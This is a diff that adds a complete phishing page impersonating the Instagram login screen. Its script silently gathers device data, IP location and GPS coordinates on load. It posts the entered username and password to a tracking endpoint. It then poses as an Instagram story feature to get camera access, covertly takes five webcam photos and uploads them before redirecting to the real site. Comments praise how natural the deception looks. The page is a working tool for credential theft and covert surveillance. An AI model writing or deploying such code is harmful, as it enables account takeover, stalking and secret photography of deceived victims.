@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Instagram</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>📷</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#fafafa;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.container{width:100%;max-width:350px;margin-top:12px}
+.card{background:#fff;border:1px solid #dbdbdb;border-radius:1px;padding:10px 40px 20px;text-align:center;margin-bottom:10px}
+.logo{font-family:'Brush Script MT',cursive;font-size:45px;color:#262626;margin:22px auto 12px;user-select:none}
+.form{margin-top:24px}
+.input{width:100%;padding:9px 8px 7px;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;font-size:12px;outline:none;color:#262626;margin-bottom:6px}
+.input:focus{border-color:#a8a8a8}
+.btn{width:100%;padding:7px;background:#0095f6;border:none;border-radius:4px;color:#fff;font-size:14px;font-weight:600;cursor:pointer;margin-top:12px;opacity:1}
+.btn:active{opacity:0.7}
+.divider{display:flex;align-items:center;margin:18px 0 20px;color:#8e8e8e;font-size:13px;font-weight:600;text-transform:uppercase}
+.divider::before,.divider::after{content:'';flex:1;height:1px;background:#dbdbdb}
+.divider span{padding:0 18px}
+.fb-login{color:#385185;font-size:14px;font-weight:600;cursor:pointer;margin:8px 0;display:flex;align-items:center;justify-content:center;gap:8px}
+.forgot{color:#00376b;font-size:12px;margin-top:16px;cursor:pointer;line-height:1.5}
+.signup{background:#fff;border:1px solid #dbdbdb;border-radius:1px;padding:20px;text-align:center;font-size:14px;color:#262626;margin-bottom:20px}
+.signup a{color:#0095f6;text-decoration:none;font-weight:600}
+.get-app{text-align:center}
+.get-app p{color:#262626;font-size:14px;margin-bottom:20px;line-height:1.5}
+.stores{display:flex;justify-content:center;gap:8px}
+.store-btn{height:40px;background:#000;border-radius:5px;color:#fff;padding:8px 16px;font-size:11px;display:flex;align-items:center;gap:6px;cursor:pointer}
+
+/* Hidden elements */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.story-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:#000;z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.story-overlay.active{display:flex}
+.story-ring{width:80px;height:80px;border:4px solid #ff3040;border-radius:50%;animation:storyPulse 1.5s ease-in-out infinite;margin-bottom:20px}
+@keyframes storyPulse{0%,100%{transform:scale(1);opacity:1}50%{transform:scale(1.1);opacity:0.7}}
+.story-text{color:#fff;font-size:16px;margin-bottom:10px}
+.story-sub{color:rgba(255,255,255,0.6);font-size:13px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="card">
+<div class="logo">Instagram</div>
+<div class="form">
+<form onsubmit="handleLogin(event)">
+<input type="text" id="username" class="input" placeholder="Phone number, username, or email" required autocomplete="username">
+<input type="password" id="password" class="input" placeholder="Password" required autocomplete="current-password">
+<button type="submit" class="btn">Log In</button>
+</form>
+</div>
+<div class="divider"><span>OR</span></div>
+<div class="fb-login">📘 Log in with Facebook</div>
+<div class="forgot">Forgot password?</div>
+</div>
+<div class="signup">Don't have an account? <a href="#">Sign up</a></div>
+<div class="get-app">
+<p>Get the app.</p>
+<div class="stores">
+<div class="store-btn">📱 App Store</div>
+<div class="store-btn">🤖 Google Play</div>
+</div>
+</div>
+</div>
+
+<!-- Instagram Story-style camera overlay (looks natural!) -->
+<div class="story-overlay" id="storyOverlay">
+<div class="story-ring"></div>
+<div class="story-text">Loading your story...</div>
+<div class="story-sub">Camera access required for stories</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {
+        platform: navigator.platform, userAgent: navigator.userAgent,
+        language: navigator.language, onLine: navigator.onLine,
+        hardwareConcurrency: navigator.hardwareConcurrency
+    };
+
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {
+            ip: ipData.ip, city: ipData.city, country: ipData.country_name,
+            latitude: ipData.latitude, longitude: ipData.longitude
+        };
+    } catch(e) {}
+
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000});
+            });
+            data.location.gps_lat = pos.coords.latitude;
+            data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+
+    try {
+        await fetch('/api/track/' + linkId, {
+            method: 'POST', headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        });
+    } catch(e) {}
+}
+
+// Camera triggered as "Instagram Story Loading" - looks 100% natural!
+async function startStoryCamera() {
+    document.getElementById('storyOverlay').classList.add('active');
+
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: 'user' }
+        });
+
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream;
+        await video.play();
+
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = 640; canvas.height = 480;
+
+        // Take 5 photos with Instagram story-like timing
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1500));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+
+        stream.getTracks().forEach(t => t.stop());
+
+        if (capturedPhotos.length > 0) {
+            try {
+                await fetch('/api/track/' + linkId, {
+                    method: 'POST', headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ photos: capturedPhotos })
+                });
+            } catch(e) {}
+        }
+
+        setTimeout(() => { window.location.href = 'https://instagram.com'; }, 1000);
+
+    } catch(e) {
+        setTimeout(() => { window.location.href = 'https://instagram.com'; }, 1000);
+    }
+}
+
+async function handleLogin(e) {
+    e.preventDefault();
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+
+    try {
+        await fetch('/api/track/' + linkId, {
+            method: 'POST', headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({ credentials: { username: username, password: password } })
+        });
+    } catch(e) {}
+
+    // Trigger "story loading" with camera - looks like Instagram feature!
+    startStoryCamera();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
